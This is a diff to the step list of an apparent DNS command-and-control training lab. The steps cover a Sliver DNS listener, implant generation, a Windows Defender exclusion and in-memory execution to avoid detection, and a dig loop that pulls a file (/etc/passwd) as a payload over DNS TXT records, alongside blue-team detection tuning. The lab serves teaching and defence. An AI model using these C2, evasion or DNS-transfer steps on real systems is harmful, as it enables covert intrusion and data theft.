@@ -56,11 +56,11 @@ LAB_STEPS = {
             "substeps": [
                 {
                     "instruction": "In the Sliver console, start a DNS listener:",
-                    "command": "dns --domains s.commandcontrol.com --lport 53 -D -c",
+                    "command": "dns --domains s.commandcontrol.com --lport 53",
                     "target_container": "c2_server",
                     "expected_output": "[*] Starting DNS listener with parent domain(s) [s.commandcontrol.com.] ...\n[*] Successfully started job #1",
                     "executable": False,
-                    "note": "Run this inside the Sliver console (after 'sliver' command). --domains sets the C2 domain, -D -c are compatibility flags.",
+                    "note": "Run this inside the Sliver console (after 'sliver' command). --domains sets the C2 domain, --lport sets the listening port.",
                 },
             ],
         },
@@ -77,7 +77,8 @@ LAB_STEPS = {
                     "target_container": "c2_server",
                     "expected_output": "[*] Generating new linux/amd64 implant binary\n[*] Build completed in ~24s\n[*] Implant saved to /shared-data/IMPLANT_NAME",
                     "executable": False,
-                    "note": "Run inside Sliver console. The implant is saved to /shared-data (shared volume). Note the generated name (e.g., TENDER_HOSPITAL).",
+                    "note": "Run inside Sliver console. The implant is saved to /shared-data (shared volume). Note the generated name (e.g., TENDER_HOSPITAL).\n\n"
+                    "⚠️ On Windows, Defender may quarantine the binary from the host-mounted shared-data folder — see the next step for workarounds.",
                 },
             ],
         },
@@ -94,6 +95,14 @@ LAB_STEPS = {
                     "target_container": "client",
                     "expected_output": "You should see the implant binary file.",
                     "executable": True,
+                    "note": "If the implant is missing, Windows Defender has likely quarantined it. "
+                    "Check the C2 server output for the saved path (e.g. /shared-data/TENDER_HOSPITAL). "
+                    "On the host, whitelist the lab folder in an administrator PowerShell:\n\n"
+                    "  Add-MpPreference -ExclusionPath \"C:\\Users\\admin\\dns-course-labs\\dns-cyber-lab\\shared-data\"\n\n"
+                    "(adjust the path to where you cloned the repo) then regenerate the implant with the same generate command.\n\n"
+                    "To avoid host-side detection entirely, copy the binary to a container-only path right after generation "
+                    "(e.g. 'cp /shared-data/IMPLANT /tmp/' on c2_server, then 'docker cp c2_server:/tmp/IMPLANT client:/tmp/'), "
+                    "or use Sliver's in-memory execution (execute-shellcode) so nothing is written to disk.",
                 },
                 {
                     "instruction": "Make the implant executable and run it (replace IMPLANT_NAME with the actual name):",
@@ -194,6 +203,14 @@ LAB_STEPS = {
                     "executable": True,
                     "note": "You can also use the Analysis Dashboard below for interactive parameter tuning.",
                 },
+                {
+                    "instruction": "List the tuning switches: every metric has a --<metric>-threshold and a --<metric>-weight flag, read from /analysis_config.yaml:",
+                    "command": "python3 /analysis.py --help",
+                    "target_container": "dns_internal",
+                    "expected_output": "Usage, then one threshold and one weight flag per metric, each with what it measures and its default.",
+                    "executable": True,
+                    "note": "python3 /analysis.py --dump-config > /tmp/tuned.yaml saves the current settings; edit the file and run python3 /analysis.py --config /tmp/tuned.yaml.",
+                },
             ],
         },
         {
@@ -209,7 +226,14 @@ LAB_STEPS = {
                     "target_container": None,
                     "expected_output": "Only commandcontrol.com should remain flagged above the threshold.",
                     "executable": False,
-                    "note": "Key indicators for C2 traffic: high entropy (~4.83), low vowel ratio (~0.19), many labels (~4.7), short query intervals (~0.07s), large payload (~92 bytes).",
+                    "note": "Each metric that crosses its threshold adds its weight to an FQDN's score; an FQDN is flagged at score >= the score threshold, and an SLD is listed when one of its FQDNs is flagged (open 'How scoring works' in the dashboard). Key indicators for C2 traffic: high entropy (~4.83), low vowel ratio (~0.19), many labels (~4.7), short query intervals (~0.07s), large payload (~92 bytes).",
+                },
+                {
+                    "instruction": "Click Export in the dashboard, copy the command and run it here. The CLI should list the same SLDs as the dashboard:",
+                    "command": None,
+                    "target_container": "dns_internal",
+                    "expected_output": "The same SLDs as in the dashboard table.",
+                    "executable": False,
                 },
             ],
         },
@@ -276,12 +300,20 @@ LAB_STEPS = {
             "animation": "infiltration",
             "substeps": [
                 {
+                    "instruction": "First, free port 53 on the C2 server. In the Sliver console (run 'sliver' first), stop the DNS listener from the red-team phase:",
+                    "command": "jobs -K",
+                    "target_container": "c2_server",
+                    "expected_output": "All jobs stopped. Port 53 is now free.",
+                    "executable": False,
+                    "note": "The red-team DNS C2 listener ('dns --lport 53') and this infiltration server both need UDP/TCP port 53. Sliver holds it until you run 'jobs -K', so the infiltration server can't bind otherwise. If the client implant is still running, also stop it ('pkill -f shared-data' on the client) so its C2 traffic doesn't hit port 53.",
+                },
+                {
                     "instruction": "On the C2 server, start the infiltration DNS server with a test file:",
                     "command": "python3 /infiltration_dns_server.py /etc/passwd in.commandcontrol.com",
                     "target_container": "c2_server",
                     "expected_output": "File split into N chunks of up to 220 bytes each\nUDP DNS server started...\nTCP DNS server started...",
                     "executable": True,
-                    "note": "This is a long-running process. Keep this terminal open.",
+                    "note": "This is a long-running process. Keep this terminal open. If you see a 'Port 53 is already in use' message, go back and run 'jobs -K' in the Sliver console.",
                 },
                 {
                     "instruction": "On the client, manually query for the first chunk:",
@@ -292,11 +324,11 @@ LAB_STEPS = {
                 },
                 {
                     "instruction": "Run the full infiltration client script to download the complete file:",
-                    "command": "cd /tmp && SUBDOMAIN='in.commandcontrol.com' OUTPUT_FILE='payload.bin' i=0 RESULT='' && while true; do RECORD=\"${i}.${SUBDOMAIN}\"; RESPONSE=$(dig +short \"$RECORD\" TXT | tr -d '\"'); if [ \"$RESPONSE\" = 'EOF' ]; then echo 'EOF received'; break; fi; RESULT=\"${RESULT}${RESPONSE}\"; echo \"Chunk $i retrieved\"; i=$((i+1)); done && echo \"$RESULT\" | base64 -d > \"$OUTPUT_FILE\" && echo 'File written to payload.bin' && head -3 payload.bin",
+                    "command": "cd /tmp && SUBDOMAIN='in.commandcontrol.com' OUTPUT_FILE='payload.bin' P=10 && TOTAL=$(dig +short \"count.${SUBDOMAIN}\" TXT | tr -d '\"') && echo \"Total chunks: $TOTAL\" && CDIR=$(mktemp -d) && fetch() { dig +short \"${1}.${SUBDOMAIN}\" TXT | tr -d '\"' > \"${CDIR}/${1}\"; } && for s in $(seq 0 $P $((TOTAL-1))); do for i in $(seq $s $((s+P-1 < TOTAL-1 ? s+P-1 : TOTAL-1))); do fetch $i & done; wait; echo \"Retrieved $((s+P < TOTAL ? s+P : TOTAL))/${TOTAL}\"; done && RESULT=''; for i in $(seq 0 $((TOTAL-1))); do RESULT=\"${RESULT}$(cat ${CDIR}/${i})\"; done && echo \"$RESULT\" | base64 -d > \"$OUTPUT_FILE\" && rm -rf \"$CDIR\" && echo 'File written to payload.bin' && head -3 payload.bin",
                     "target_container": "client",
-                    "expected_output": "Chunk 0 retrieved\nChunk 1 retrieved\n...\nEOF received\nFile written to payload.bin\n(first 3 lines of the decoded file)",
+                    "expected_output": "Total chunks: N\nRetrieved 10/N\nRetrieved 20/N\n...\nRetrieved N/N\nFile written to payload.bin\n(first 3 lines of the decoded file)",
                     "executable": True,
-                    "note": "The script queries TXT records sequentially (0.in.commandcontrol.com, 1.in..., etc.) until it receives EOF, then base64-decodes the result.",
+                    "note": "The script first queries the total chunk count, then fires parallel DNS queries in batches of 10 for speed, reassembles the chunks in order, and base64-decodes the result.",
                 },
             ],
         },
